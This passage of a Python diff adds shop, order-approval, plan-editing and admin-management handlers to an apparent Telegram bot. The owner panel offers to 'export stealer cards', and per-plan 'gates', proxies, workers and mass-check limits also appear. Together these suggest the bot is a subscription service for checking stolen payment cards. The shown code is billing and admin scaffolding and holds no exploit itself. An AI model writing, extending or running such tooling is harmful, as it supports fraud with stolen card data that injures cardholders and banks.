+        parse_mode="HTML",
+        reply_markup=payment_buttons,
+        disable_web_page_preview=True,
+    )
+
+async def shop_paid_callback(call: types.CallbackQuery, state: FSMContext):
+    fsm_data = await state.get_data()
+    if not fsm_data.get("plan_price"):
+        await call.answer("No plan selected", show_alert=True)
+        return
+    await ShopStates.entering_txid.set()
+    await call.answer()
+    await call.message.edit_text(
+        f'{ui_head("𝗧𝗥𝗔𝗡𝗦𝗔𝗖𝗧𝗜𝗢𝗡 𝗜𝗗", E_STAR)}\n\n'
+        f'{ui_note("Send your transaction ID or hash, then hit send")}',
+        parse_mode="HTML",
+        disable_web_page_preview=True,
+    )
+
+async def shop_cancel_callback(call: types.CallbackQuery, state: FSMContext):
+    await state.finish()
+    await call.answer("Cancelled")
+    account_back = {
+        "inline_keyboard": [[{
+            "text": "𝗕𝗮𝗰𝗸",
+            "callback_data": "joined_account",
+            "style": "success",
+            "icon_custom_emoji_id": "5445408306669582934",
+        }]]
+    }
+    await call.message.edit_text(
+        f'{ui_head("𝗢𝗥𝗗𝗘𝗥 𝗖𝗔𝗡𝗖𝗘𝗟𝗟𝗘𝗗", E_FAIL)}\n\n'
+        f'{ui_note("No payment was processed")}',
+        parse_mode="HTML",
+        reply_markup=account_back,
+    )
+
+async def shop_txid_message(message: types.Message, state: FSMContext):
+    tx_id = (message.text or "").strip()
+    if len(tx_id) < 10 or not re.match(r'^[a-zA-Z0-9]+$', tx_id):
+        await message.reply(
+            f'{ui_head("𝗜𝗡𝗩𝗔𝗟𝗜𝗗 𝗧𝗫 𝗜𝗗", E_FAIL)}\n\n'
+            f'{ui_note("Must be at least 10 alphanumeric characters")}',
+            parse_mode="HTML",
+        )
+        return
+
+    fsm_data = await state.get_data()
+    plan_price = fsm_data.get("plan_price", 0)
+    plan_tries = fsm_data.get("plan_tries", 0)
+    await state.finish()
+
+    uid = message.from_user.id
+    name = message.from_user.first_name or "User"
+    uname = message.from_user.username or ""
+    user_info = {"name": name, "username": uname}
+    order = create_order(uid, plan_price, plan_tries, tx_id, user_info)
+    oid = order["id"]
+
+    await message.reply(
+        f'{ui_head("𝗢𝗥𝗗𝗘𝗥 𝗦𝗨𝗕𝗠𝗜𝗧𝗧𝗘𝗗", E_OK)}\n\n'
+        f'{ui_kv("𝗢𝗿𝗱𝗲𝗿", f"#{oid}")}\n'
+        f'{ui_kv("𝗣𝗹𝗮𝗻", f"${plan_price} · {plan_tries} tries")}\n'
+        f'{ui_kv("𝗧𝗫 𝗜𝗗", tx_id)}\n\n'
+        f'{ui_note("Wait up to 2 hours for verification")}',
+        parse_mode="HTML",
+    )
+
+    uname_display = f"@{html.escape(uname)}" if uname else "none"
+    owner_text = (
+        f'{ui_head(f"𝗡𝗘𝗪 𝗢𝗥𝗗𝗘𝗥 #{oid}", E_STAR)}\n\n'
+        f'{ui_kv("𝗨𝘀𝗲𝗿", f"{html.escape(name)}  {uname_display}", mono=False)}\n'
+        f'{ui_kv("𝗜𝗗", uid)}\n'
+        f'{ui_kv("𝗣𝗹𝗮𝗻", f"${plan_price} · {plan_tries} tries")}\n'
+        f'{ui_kv("𝗧𝗫 𝗜𝗗", tx_id)}'
+    )
+    owner_buttons = {
+        "inline_keyboard": [[
+            {
+                "text": "𝗔𝗽𝗽𝗿𝗼𝘃𝗲",
+                "callback_data": f"shopord:a:{oid}",
+                "style": "success",
+                "icon_custom_emoji_id": "5260726538302660868",
+            },
+            {
+                "text": "𝗥𝗲𝗷𝗲𝗰𝘁",
+                "callback_data": f"shopord:r:{oid}",
+                "style": "danger",
+                "icon_custom_emoji_id": "5260342697075416641",
+            },
+        ]]
+    }
+    for owner in OWNER_IDS:
+        try:
+            await bot.send_message(
+                owner, owner_text, parse_mode="HTML", reply_markup=owner_buttons,
+            )
+        except Exception:
+            logger.exception("Failed to notify owner %s about order #%s", owner, oid)
+
+async def order_approve_callback(call: types.CallbackQuery):
+    if not _is_owner(call.from_user.id):
+        await call.answer("Not authorized", show_alert=True)
+        return
+    parts = call.data.split(":")
+    if len(parts) != 3:
+        await call.answer()
+        return
+    oid = int(parts[2])
+    order = get_order(oid)
+    if not order:
+        await call.answer("Order not found", show_alert=True)
+        return
+    if order["status"] != "pending":
+        await call.answer(f"Order already {order['status']}", show_alert=True)
+        return
+
+    update_order_status(oid, "approved")
+    await call.answer("Approved")
+
+    try:
+        await call.message.edit_text(
+            call.message.text + f"\n\n<b>𝗔𝗽𝗽𝗿𝗼𝘃𝗲𝗱</b> {E_OK}",
+            parse_mode="HTML",
+        )
+    except Exception:
+        pass
+
+    try:
+        await bot.send_message(
+            order["user_id"],
+            f'{ui_head("𝗢𝗥𝗗𝗘𝗥 𝗔𝗣𝗣𝗥𝗢𝗩𝗘𝗗", E_OK)}\n\n'
+            f'{ui_kv("𝗢𝗿𝗱𝗲𝗿", f"#{oid}")}\n\n'
+            f'{ui_note("Contact owner for your redeem key")}',
+            parse_mode="HTML",
+        )
+    except Exception:
+        logger.warning("Could not notify user %s about approved order #%s", order["user_id"], oid)
+
+async def order_reject_callback(call: types.CallbackQuery):
+    if not _is_owner(call.from_user.id):
+        await call.answer("Not authorized", show_alert=True)
+        return
+    parts = call.data.split(":")
+    if len(parts) != 3:
+        await call.answer()
+        return
+    oid = int(parts[2])
+    order = get_order(oid)
+    if not order:
+        await call.answer("Order not found", show_alert=True)
+        return
+    if order["status"] != "pending":
+        await call.answer(f"Order already {order['status']}", show_alert=True)
+        return
+
+    update_order_status(oid, "rejected")
+    await call.answer("Rejected")
+
+    try:
+        await call.message.edit_text(
+            call.message.text + f"\n\n<b>𝗥𝗲𝗷𝗲𝗰𝘁𝗲𝗱</b> {E_FAIL}",
+            parse_mode="HTML",
+        )
+    except Exception:
+        pass
+
+    try:
+        await bot.send_message(
+            order["user_id"],
+            f'{ui_head("𝗢𝗥𝗗𝗘𝗥 𝗥𝗘𝗝𝗘𝗖𝗧𝗘𝗗", E_FAIL)}\n\n'
+            f'{ui_kv("𝗢𝗿𝗱𝗲𝗿", f"#{oid}")}\n\n'
+            f'{ui_note("Contact support if you think this is a mistake")}',
+            parse_mode="HTML",
+        )
+    except Exception:
+        logger.warning("Could not notify user %s about rejected order #%s", order["user_id"], oid)
+
+async def callback_owner_panel(call: types.CallbackQuery):
+    if not _is_owner(call.from_user.id):
+        await call.answer("Not authorized", show_alert=True)
+        return
+    await call.answer("Owner panel", show_alert=False)
+    settings = get_settings()
+    bot_enabled = settings.get("bot_enabled", True)
+    toggle_text = "𝗢𝗳𝗳" if bot_enabled else "𝗢𝗻"
+    toggle_style = "danger" if bot_enabled else "success"
+    text = (
+        f'{ui_head("𝗢𝗪𝗡𝗘𝗥 𝗣𝗔𝗡𝗘𝗟", E_CROWN)}\n\n'
+        f'{ui_section("𝗞𝗲𝘆𝘀 &amp; 𝗣𝗹𝗮𝗻𝘀", E_STAR)}\n'
+        f'{ui_cmd("/gkey [uses] [plan]", "generate a shared key")}\n'
+        f'{ui_cmd("/addp [uid] [plan]", "add plan to user")}\n'
+        f'{ui_cmd("/rmp [uid]", "remove plan")}\n'
+        f'{ui_cmd("/bal [uid]", "check user plan")}\n'
+        f'{ui_cmd("/set_lmt [n]", "set mass limit")}\n\n'
+        f'{ui_section("𝗨𝘀𝗲𝗿𝘀", E_USER)}\n'
+        f'{ui_cmd("/usersp", "list premium users")}\n'
+        f'{ui_cmd("/stats", "bot statistics")}\n'
+        f'{ui_cmd("/broad [msg]", "broadcast")}\n'
+        f'{ui_cmd("/add_adm [uid]", "grant admin")}\n\n'
+        f'{ui_section("𝗣𝗿𝗼𝘅𝘆", E_GEAR)}\n'
+        f'{ui_cmd("/sys_proxy", "system proxy")}\n'
+        f'{ui_cmd("/spoiler", "toggle spoiler")}\n\n'
+        f'{ui_section("𝗘𝘅𝗽𝗼𝗿𝘁", E_SPARKLE)}\n'
+        f'{ui_cmd("/exp", "export stealer cards")}'
+    )
+    owner_kb = {"inline_keyboard": [
+        [
+            {
+                "text": toggle_text,
+                "callback_data": "botctl:toggle",
+                "icon_custom_emoji_id": "5260726538302660868" if bot_enabled else "5260342697075416641",
+                "style": toggle_style,
+            },
+            {
+                "text": "𝗥𝗲𝘀𝘁𝗮𝗿𝘁",
+                "callback_data": "botctl:restart",
+                "icon_custom_emoji_id": "5303040337059543238",
+                "style": "primary",
+            },
+        ],
+        [
+            {
+                "text": "𝗘𝗱𝗶𝘁 𝗣𝗹𝗮𝗻𝘀",
+                "callback_data": f"{PE}main",
+                "icon_custom_emoji_id": "5373346752671804066",
+                "style": "primary",
+            },
+        ],
+        [
+            {
+                "text": "𝗕𝗮𝗰𝗸",
+                "callback_data": "joined_back",
+                "icon_custom_emoji_id": "5445408306669582934",
+                "style": "success",
+            }
+        ],
+    ]}
+    await call.message.edit_text(
+        text,
+        parse_mode="HTML",
+        reply_markup=owner_kb,
+        disable_web_page_preview=True,
+    )
+
+async def callback_admin_panel(call: types.CallbackQuery):
+    if not await _is_staff(call.from_user.id):
+        await call.answer("Not authorized", show_alert=True)
+        return
+    await call.answer("Admin panel", show_alert=False)
+    text = (
+        f'{ui_head("𝗔𝗗𝗠𝗜𝗡 𝗣𝗔𝗡𝗘𝗟", E_BOLT)}\n\n'
+        f'{ui_section("𝗞𝗲𝘆𝘀 &amp; 𝗣𝗹𝗮𝗻𝘀", E_STAR)}\n'
+        f'{ui_cmd("/gkey [uses] [plan]", "generate a shared key")}\n'
+        f'{ui_cmd("/addp [plan] [uid]", "add plan to user")}\n'
+        f'{ui_cmd("/rmp [uid]", "remove plan")}\n'
+        f'{ui_cmd("/bal [uid]", "check user plan")}\n\n'
+        f'{ui_section("𝗨𝘀𝗲𝗿𝘀", E_USER)}\n'
+        f'{ui_cmd("/usersp", "list premium users")}\n'
+        f'{ui_cmd("/stats", "bot statistics")}'
+    )
+    await call.message.edit_text(
+        text,
+        parse_mode="HTML",
+        reply_markup=back_button,
+        disable_web_page_preview=True,
+    )
+
+async def callback_botctl_toggle(call: types.CallbackQuery):
+    if not _is_owner(call.from_user.id):
+        await call.answer("Not authorized", show_alert=True)
+        return
+    settings = get_settings()
+    current = settings.get("bot_enabled", True)
+    set_setting("bot_enabled", not current)
+    new_state = not current
+    await call.answer(f"Bot {'ON' if new_state else 'OFF'}")
+    toggle_text = "𝗢𝗳𝗳" if new_state else "𝗢𝗻"
+    toggle_style = "danger" if new_state else "success"
+    owner_kb = {"inline_keyboard": [
+        [
+            {
+                "text": toggle_text,
+                "callback_data": "botctl:toggle",
+                "icon_custom_emoji_id": "5260726538302660868" if new_state else "5260342697075416641",
+                "style": toggle_style,
+            },
+            {
+                "text": "𝗥𝗲𝘀𝘁𝗮𝗿𝘁",
+                "callback_data": "botctl:restart",
+                "icon_custom_emoji_id": "5303040337059543238",
+                "style": "primary",
+            },
+        ],
+        [
+            {
+                "text": "𝗘𝗱𝗶𝘁 𝗣𝗹𝗮𝗻𝘀",
+                "callback_data": f"{PE}main",
+                "icon_custom_emoji_id": "5373346752671804066",
+                "style": "primary",
+            },
+        ],
+        [
+            {
+                "text": "𝗕𝗮𝗰𝗸",
+                "callback_data": "joined_back",
+                "icon_custom_emoji_id": "5445408306669582934",
+                "style": "success",
+            }
+        ],
+    ]}
+    await call.message.edit_reply_markup(reply_markup=owner_kb)
+
+async def callback_botctl_restart(call: types.CallbackQuery):
+    if not _is_owner(call.from_user.id):
+        await call.answer("Not authorized", show_alert=True)
+        return
+    await call.answer("Restarting…")
+    await call.message.edit_text(
+        f"{ui_head('𝗥𝗘𝗦𝗧𝗔𝗥𝗧𝗘𝗗', E_OK)}",
+        parse_mode="HTML",
+    )
+    await asyncio.sleep(0.6)
+    os.execl(sys.executable, sys.executable, *sys.argv)
+
+# ── Plan Editing (Owner) ──────────────────────────────────────────────────────
+
+_PLAN_FIELDS = ["name", "days", "price", "workers"]
+_PLAN_FIELD_LABELS = {"name": "𝗡𝗮𝗺𝗲", "days": "𝗗𝗮𝘆𝘀", "price": "𝗣𝗿𝗶𝗰𝗲", "workers": "𝗪𝗼𝗿𝗸𝗲𝗿𝘀"}
+
+def _plans_list_text() -> str:
+    plans = get_all_plans()
+    lines = []
+    for pk, p in plans.items():
+        lines.append(
+            f'<code>{pk}</code>{TAB}<b>{html.escape(p["name"])}</b>\n'
+            f'{TAB}<code>{p["days"]}d</code> · '
+            f'<code>{html.escape(str(p["price"]))}</code> · <code>{p["workers"]}w</code>'
+        )
+    plan_display = "\n\n".join(lines) if lines else "No plans yet"
+    return (
+        f'{ui_head("𝗣𝗟𝗔𝗡𝗦", E_STAR)}\n\n'
+        f'{plan_display}\n\n'
+        f'{ui_note("Tap a plan to edit or remove")}'
+    )
+
+def _plans_list_markup() -> dict:
+    plans = get_all_plans()
+    rows = []
+    for pk, p in plans.items():
+        rows.append([{
+            "text": f"{pk}: {p['name']} — {p['price']}",
+            "callback_data": f"{PE}e:{pk}",
+            "icon_custom_emoji_id": "5296587908906511469",
+            "style": "primary",
+        }])
+    rows.append([{
+        "text": "𝗡𝗲𝘄 𝗣𝗹𝗮𝗻",
+        "callback_data": f"{PE}add",
+        "icon_custom_emoji_id": "5258165702707125574",
+        "style": "success",
+    }])
+    rows.append([{
+        "text": "𝗢𝘄𝗻𝗲𝗿 𝗣𝗮𝗻𝗲𝗹",
+        "callback_data": "owner_panel",
+        "icon_custom_emoji_id": "5445408306669582934",
+        "style": "success",
+    }])
+    return {"inline_keyboard": rows}
+
+def _plan_edit_markup(pk: str) -> dict:
+    rows = []
+    row = []
+    for f in _PLAN_FIELDS:
+        row.append({
+            "text": f"𝗘𝗱𝗶𝘁 {_PLAN_FIELD_LABELS[f]}",
+            "callback_data": f"{PE}f:{pk}:{f}",
+            "icon_custom_emoji_id": "5296587908906511469",
+            "style": "primary",
+        })
+        if len(row) == 2:
+            rows.append(row)
+            row = []
+    if row:
+        rows.append(row)
+    rows.append([
+        {"text": "𝗘𝗱𝗶𝘁 𝗚𝗮𝘁𝗲𝘀", "callback_data": f"{PE}g:{pk}",
+         "icon_custom_emoji_id": "5134452506935427991", "style": "primary"},
+    ])
+    rows.append([
+        {"text": "𝗥𝗲𝗺𝗼𝘃𝗲 𝗣𝗹𝗮𝗻", "callback_data": f"{PE}d:{pk}",
+         "icon_custom_emoji_id": "5260342697075416641", "style": "danger"},
+    ])
+    rows.append([
+        {"text": "𝗣𝗹𝗮𝗻 𝗟𝗶𝘀𝘁", "callback_data": f"{PE}main",
+         "icon_custom_emoji_id": "5445408306669582934", "style": "success"},
+    ])
+    return {"inline_keyboard": rows}
+
+def _plan_detail_text(pk: str) -> str | None:
+    p = get_plan(pk)
+    if not p:
+        return None
+    return (
+        f'{ui_head("𝗣𝗟𝗔𝗡", E_STAR)}\n\n'
+        f'<b>𝗞𝗲𝘆</b>{TAB}<code>{html.escape(pk)}</code>\n'
+        f'<b>𝗡𝗮𝗺𝗲</b>{TAB}{html.escape(p["name"])}\n'
+        f'{ui_kv("𝗗𝗮𝘆𝘀", p["days"])}\n'
+        f'<b>𝗣𝗿𝗶𝗰𝗲</b>{TAB}<code>{html.escape(str(p["price"]))}</code>\n'
+        f'{ui_kv("𝗪𝗼𝗿𝗸𝗲𝗿𝘀", p["workers"])}'
+    )
+
+def _plan_gates_text(pk: str) -> str | None:
+    p = get_plan(pk)
+    if not p:
+        return None
+    gates = p.get("gates") or {}
+    lines = []
+    for g, label in _GATES.items():
+        state = f"{E_OK} 𝗢𝗻" if gates.get(g, True) else f"{E_FAIL} 𝗢𝗳𝗳"
+        lines.append(f"<b>{label}</b>{TAB}{state}")
+    return (
+        f'{ui_head("𝗣𝗟𝗔𝗡 𝗚𝗔𝗧𝗘𝗦", E_CAPTCHA)}\n\n'
+        f'<b>𝗞𝗲𝘆</b>{TAB}<code>{html.escape(pk)}</code>\n'
+        f'<b>𝗡𝗮𝗺𝗲</b>{TAB}{html.escape(p["name"])}\n\n'
+        + "\n".join(lines)
+        + f'\n\n{ui_note("Tap a gate to toggle it")}'
+    )
+
+def _plan_gates_markup(pk: str) -> dict:
+    p = get_plan(pk) or {}
+    gates = p.get("gates") or {}
+    rows = []
+    for g, label in _GATES.items():
+        on = gates.get(g, True)
+        rows.append([{
+            "text": label,
+            "callback_data": f"{PE}t:{pk}:{g}",
+            "icon_custom_emoji_id": "5260726538302660868" if on else "5260342697075416641",
+            "style": "success" if on else "danger",
+        }])
+    rows.append([
+        {"text": "𝗕𝗮𝗰𝗸", "callback_data": f"{PE}e:{pk}",
+         "icon_custom_emoji_id": "5445408306669582934", "style": "success"},
+    ])
+    return {"inline_keyboard": rows}
+
+async def callback_planedit(call: types.CallbackQuery, state: FSMContext):
+    if not _is_owner(call.from_user.id):
+        await call.answer("Not authorized", show_alert=True)
+        return
+
+    data = call.data or ""
+    rest = data[len(PE):]
+    parts = rest.split(":", 2)
+    sub = parts[0] if parts else ""
+
+    # ── Plans list ────────────────────────────────────────────────────────
+    if sub == "main":
+        await state.finish()
+        await call.message.edit_text(
+            _plans_list_text(), parse_mode="HTML", reply_markup=_plans_list_markup())
+        await call.answer()
+        return
+
+    # ── View / edit single plan ───────────────────────────────────────────
+    if sub == "e" and len(parts) >= 2:
+        pk = parts[1]
+        text = _plan_detail_text(pk)
+        if not text:
+            await call.answer("Plan not found", show_alert=True)
+            return
+        await state.finish()
+        await call.message.edit_text(
+            text, parse_mode="HTML", reply_markup=_plan_edit_markup(pk))
+        await call.answer()
+        return
+
+    # ── Plan gates view ───────────────────────────────────────────────────
+    if sub == "g" and len(parts) >= 2:
+        pk = parts[1]
+        text = _plan_gates_text(pk)
+        if not text:
+            await call.answer("Plan not found", show_alert=True)
+            return
+        await state.finish()
+        await call.message.edit_text(
+            text, parse_mode="HTML", reply_markup=_plan_gates_markup(pk))
+        await call.answer()
+        return
+
+    # ── Toggle a plan gate ────────────────────────────────────────────────
+    if sub == "t" and len(parts) >= 3:
+        pk = parts[1]
+        gate = parts[2]
+        if gate not in _GATES:
+            await call.answer("Unknown gate", show_alert=True)
+            return
+        p = get_plan(pk)
+        if not p:
+            await call.answer("Plan not found", show_alert=True)
+            return
+        new_state = not (p.get("gates") or {}).get(gate, True)
+        await asyncio.to_thread(set_plan_gate, pk, gate, new_state)
+        await call.answer(f"{'On' if new_state else 'Off'}")
+        text = _plan_gates_text(pk)
+        if text:
+            await call.message.edit_text(
+                text, parse_mode="HTML", reply_markup=_plan_gates_markup(pk))
+        return
+
+    # ── Edit a plan field ─────────────────────────────────────────────────
+    if sub == "f" and len(parts) >= 3:
+        pk = parts[1]
+        field = parts[2]
+        if field not in _PLAN_FIELDS:
+            await call.answer()
+            return
+        p = get_plan(pk)
+        if not p:
+            await call.answer("Plan not found", show_alert=True)
+            return
+        label = _PLAN_FIELD_LABELS[field]
+        current = p.get(field, "—")
+        prompt = f'Send the new <b>{label}</b> value'
+        await state.set_state(PlanEditStates.waiting_field_value)
+        await state.update_data(pe_target="plan_field", pe_pk=pk, pe_field=field)
+        await call.message.edit_text(
+            f'{ui_head("𝗘𝗗𝗜𝗧 𝗣𝗟𝗔𝗡", E_BOLT)}\n\n'
+            f'<b>𝗞𝗲𝘆</b>{TAB}<code>{html.escape(pk)}</code>\n\n'
+            f'{prompt}\n'
+            f'<b>𝗖𝘂𝗿𝗿𝗲𝗻𝘁</b>{TAB}<code>{html.escape(str(current))}</code>',
+            parse_mode="HTML",
+            reply_markup={"inline_keyboard": [[
+                {"text": "𝗕𝗮𝗰𝗸", "callback_data": f"{PE}e:{pk}",
+                 "icon_custom_emoji_id": "5445408306669582934", "style": "success"},
+            ]]},
+        )
+        await call.answer()
+        return
+
+    # ── Add new plan ──────────────────────────────────────────────────────
+    if sub == "add":
+        await state.set_state(PlanEditStates.waiting_add_line)
+        await call.message.edit_text(
+            f'{ui_head("𝗡𝗘𝗪 𝗣𝗟𝗔𝗡", E_STAR)}\n\n'
+            f'Send plan details separated by <code>|</code>:\n'
+            f'<code>key|name|days|workers|price</code>\n\n'
+            f'{ui_note("Ex: <code>4|Trial|1|1|$2</code>")}',
+            parse_mode="HTML",
+            reply_markup={"inline_keyboard": [[
+                {"text": "𝗖𝗮𝗻𝗰𝗲𝗹", "callback_data": f"{PE}main",
+                 "icon_custom_emoji_id": "5445408306669582934", "style": "success"},
+            ]]},
+        )
+        await call.answer()
+        return
+
+    # ── Delete plan — confirmation ────────────────────────────────────────
+    if sub == "d" and len(parts) >= 2:
+        pk = parts[1]
+        p = get_plan(pk)
+        if not p:
+            await call.answer("Plan not found", show_alert=True)
+            return
+        await state.finish()
+        await call.message.edit_text(
+            f'{ui_head("𝗥𝗘𝗠𝗢𝗩𝗘 𝗣𝗟𝗔𝗡", E_FAIL)}\n\n'
+            f'<code>{html.escape(pk)}</code>{TAB}{html.escape(p["name"])}\n'
+            f'<code>{p["days"]}d</code>',
+            parse_mode="HTML",
+            reply_markup={"inline_keyboard": [[
+                {"text": "𝗬𝗲𝘀, 𝗿𝗲𝗺𝗼𝘃𝗲", "callback_data": f"{PE}y:{pk}",
+                 "icon_custom_emoji_id": "5260342697075416641", "style": "danger"},
+                {"text": "𝗡𝗼", "callback_data": f"{PE}e:{pk}",
+                 "icon_custom_emoji_id": "5445408306669582934", "style": "success"},
+            ]]},
+        )
+        await call.answer()
+        return
+
+    # ── Delete plan — confirmed ───────────────────────────────────────────
+    if sub == "y" and len(parts) >= 2:
+        pk = parts[1]
+        p = get_plan(pk)
+        if not p:
+            await call.answer("Plan not found", show_alert=True)
+            return
+        await asyncio.to_thread(delete_plan, pk)
+        await call.answer("Removed")
+        await call.message.edit_text(
+            _plans_list_text(), parse_mode="HTML", reply_markup=_plans_list_markup())
+        return
+
+    await call.answer()
+
+async def planedit_field_handler(message: types.Message, state: FSMContext):
+    if not _is_owner(message.from_user.id):
+        await state.finish()
+        return
+    text = (message.text or "").strip()
+    if text.lower() == "/cancel":
+        await state.finish()
+        await message.reply(f"{E_BOLT} <b>𝗖𝗮𝗻𝗰𝗲𝗹𝗹𝗲𝗱</b>", parse_mode="HTML")
+        return
+
+    fsm = await state.get_data()
+    target = fsm.get("pe_target", "")
+
+    if target == "plan_field":
+        pk = fsm.get("pe_pk", "")
+        field = fsm.get("pe_field", "")
+        p = get_plan(pk)
+        if not p or field not in _PLAN_FIELDS:
+            await state.finish()
+            return
+        if field in ("days", "workers"):
+            if not text.isdigit():
+                await message.reply(
+                    f"{E_FAIL} <b>𝗜𝗻𝘃𝗮𝗹𝗶𝗱 𝘃𝗮𝗹𝘂𝗲</b>\n{ui_note('Send a whole number')}",
+                    parse_mode="HTML",
+                )
+                return
+            val = int(text)
+        else:
+            val = text
+        p[field] = val
+        await asyncio.to_thread(save_plan, pk, p)
+        await state.finish()
+        label = _PLAN_FIELD_LABELS[field]
+        await message.reply(
+            f'{ui_head("𝗣𝗟𝗔𝗡 𝗨𝗣𝗗𝗔𝗧𝗘𝗗", E_OK)}\n\n'
+            f'<b>𝗞𝗲𝘆</b>{TAB}<code>{html.escape(pk)}</code>\n'
+            f'<b>{label}</b>{TAB}<code>{html.escape(str(val))}</code>',
+            parse_mode="HTML",
+        )
+        return
+
+    await state.finish()
+
+async def planedit_add_handler(message: types.Message, state: FSMContext):
+    if not _is_owner(message.from_user.id):
+        await state.finish()
+        return
+    text = (message.text or "").strip()
+    if text.lower() == "/cancel":
+        await state.finish()
+        await message.reply(f"{E_BOLT} <b>𝗖𝗮𝗻𝗰𝗲𝗹𝗹𝗲𝗱</b>", parse_mode="HTML")
+        return
+    parts = [p.strip() for p in text.split("|")]
+    if len(parts) != 5:
+        await message.reply(
+            f'{ui_head("𝗡𝗘𝗪 𝗣𝗟𝗔𝗡", E_FAIL)}\n\n'
+            f'Send <code>key|name|days|workers|price</code>\n\n'
+            f'{ui_note("Ex: <code>4|Trial|1|1|$2</code>")}',
+            parse_mode="HTML",
+        )
+        return
+    pk, name, days_s, workers_s, price = parts
+    if not pk or not name:
+        await message.reply(
+            f'{ui_head("𝗡𝗘𝗪 𝗣𝗟𝗔𝗡", E_FAIL)}\n\n'
+            f'{ui_note("Key and name cannot be empty")}',
+            parse_mode="HTML",
+        )
+        return
+    if not days_s.isdigit() or not workers_s.isdigit():
+        await message.reply(
+            f'{ui_head("𝗡𝗘𝗪 𝗣𝗟𝗔𝗡", E_FAIL)}\n\n'
+            f'{ui_note("Days and workers must be numbers")}',
+            parse_mode="HTML",
+        )
+        return
+    plan = {"name": name, "days": int(days_s), "workers": int(workers_s), "price": price}
+    await asyncio.to_thread(save_plan, pk, plan)
+    await state.finish()
+    await message.reply(
+        f'{ui_head("𝗣𝗟𝗔𝗡 𝗔𝗗𝗗𝗘𝗗", E_OK)}\n\n'
+        f'<b>𝗞𝗲𝘆</b>{TAB}<code>{html.escape(pk)}</code>\n'
+        f'<b>𝗡𝗮𝗺𝗲</b>{TAB}{html.escape(name)}\n'
+        f'{ui_kv("𝗗𝗮𝘆𝘀", days_s)}\n'
+        f'{ui_kv("𝗪𝗼𝗿𝗸𝗲𝗿𝘀", workers_s)}\n'
+        f'<b>𝗣𝗿𝗶𝗰𝗲</b>{TAB}<code>{html.escape(price)}</code>',
+        parse_mode="HTML",
+    )
+
+# ── Owner Commands ────────────────────────────────────────────────────────────
+
+_MAX_KEY_USES = 50
+
+# Admins get the top plan as well as the staff bypass, so their /sh, /msh and
+# worker count match a paying Premium user.
+_ADMIN_PLAN_KEY = "3"
+
+async def add_adm_handler(message: types.Message):
+    """`/add_adm [uid]` grants admin access, `/rm_adm [uid]` revokes it."""
+    if not _is_owner(message.from_user.id):
+        return
+    args = (message.text or "").split()
+    removing = (args[0] if args else "").lstrip("/").split("@")[0].lower() == "rm_adm"
+    ids = await asyncio.to_thread(_get_admins)
+    if len(args) < 2 or not args[1].isdigit():
+        admin_lines = "\n".join(ui_kv("𝗜𝗗", i) for i in ids) or ui_note("No admins yet")
+        await message.reply(
+            f'{ui_head("𝗔𝗗𝗠𝗜𝗡𝗦", E_USER)}\n\n'
+            f'{ui_cmd("/add_adm [uid]", "grant admin")}\n'
+            f'{ui_cmd("/rm_adm [uid]", "revoke admin")}\n\n'
+            f'{ui_section("𝗖𝘂𝗿𝗿𝗲𝗻𝘁", E_STAR)}\n'
+            f'{admin_lines}',
+            parse_mode="HTML",
+        )
+        return
+    uid = int(args[1])
+    if _is_owner(uid):
+        await message.reply(
+            f'{ui_head("𝗔𝗗𝗠𝗜𝗡𝗦", E_FAIL)}\n\n'
+            f'{ui_note("That is the owner \u2014 already full access")}',
+            parse_mode="HTML",
+        )
+        return
+
+    plan_line = ""
+    if removing:
+        if uid not in ids:
+            note = "Not an admin"
+        else:
+            ids.remove(uid)
+            await asyncio.to_thread(_set_admins, ids)
+            note = "Admin removed"
+            try:
+                await message.bot.send_message(
+                    uid,
+                    f'{ui_head("𝗔𝗗𝗠𝗜𝗡 𝗔𝗖𝗖𝗘𝗦𝗦", E_FAIL)}\n\n'
+                    f'{ui_note("Your admin access was removed")}',
+                    parse_mode="HTML",
+                )
+            except Exception:
+                pass
+    elif uid in ids:
+        note = "Already an admin"
+    else:
+        ids.append(uid)
+        await asyncio.to_thread(_set_admins, ids)
+        note = "Admin added"
+        # Same grant as /addp, so an admin also reads as a Premium user.
+        from datetime import datetime, timezone, timedelta
+        plan = await asyncio.to_thread(get_plan, _ADMIN_PLAN_KEY)
+        if plan:
+            expiry = datetime.now(tz=timezone.utc) + timedelta(days=plan["days"])
+            await asyncio.to_thread(
+                save_premium, uid,
+                premium_payload_from_plan(plan, expiry.timestamp(), plan_key=_ADMIN_PLAN_KEY),
+            )
+            plan_line = (
+                f'{ui_kv("𝗣𝗹𝗮𝗻", html.escape(str(plan["name"])))}\n'
+                f'{ui_kv("𝗘𝘅𝗽𝗶𝗿𝘆", expiry.strftime("%Y-%m-%d %H:%M UTC"))}\n'
+            )
+        else:
+            note = f"Admin added \u2014 plan {_ADMIN_PLAN_KEY} is missing, no plan granted"
+        try:
+            await message.bot.send_message(
+                uid,
+                f'{ui_head("𝗔𝗗𝗠𝗜𝗡 𝗔𝗖𝗖𝗘𝗦𝗦", E_CROWN)}\n\n'
+                f'{ui_note("You are now an admin")}\n'
+                f'{plan_line}'
+                f'\n{ui_cmd("/start", "open the Admin panel")}',
+                parse_mode="HTML",
+            )
+        except Exception:
+            pass
+
+    await message.reply(
+        f'{ui_head("𝗔𝗗𝗠𝗜𝗡𝗦", E_OK)}\n\n'
+        f'{ui_kv("𝗨𝘀𝗲𝗿", uid)}\n'
+        f'{plan_line}'
+        f'{ui_note(note)}',
+        parse_mode="HTML",
+    )
+
+async def gkey_handler(message: types.Message):
+    if not await _is_staff(message.from_user.id):
+        return
+    args = message.text.split() if message.text else []
+    if len(args) < 3:
+        plans = await asyncio.to_thread(get_all_plans)
+        plan_lines = "\n".join(
+            f"<code>{pk}</code>{TAB}{html.escape(p['name'])}"
+            for pk, p in plans.items()
+        )
+        await message.reply(
+            f'{ui_head("𝗚𝗘𝗡𝗘𝗥𝗔𝗧𝗘 𝗞𝗘𝗬𝗦", E_BOLT)}\n\n'
+            f'{ui_cmd("/gkey [uses] [plan]", "one key, [uses] redeems")}\n\n'
+            f'{ui_section("𝗣𝗹𝗮𝗻𝘀", E_STAR)}\n'
+            f'{plan_lines}\n\n'
+            f'<b>𝗞𝗲𝘆 𝗳𝗼𝗿𝗺𝗮𝘁</b>{TAB}<code>{html.escape(KEY_PREFIX)}xxxx-xxxx</code>',
+            parse_mode="HTML",
+        )
+        return
+    if not args[1].isdigit():
+        await message.reply(
+            f'{ui_head("𝗚𝗘𝗡𝗘𝗥𝗔𝗧𝗘 𝗞𝗘𝗬𝗦", E_FAIL)}\n\n'
+            f'{ui_note("Uses must be a number")}',
+            parse_mode="HTML",
+        )
+        return
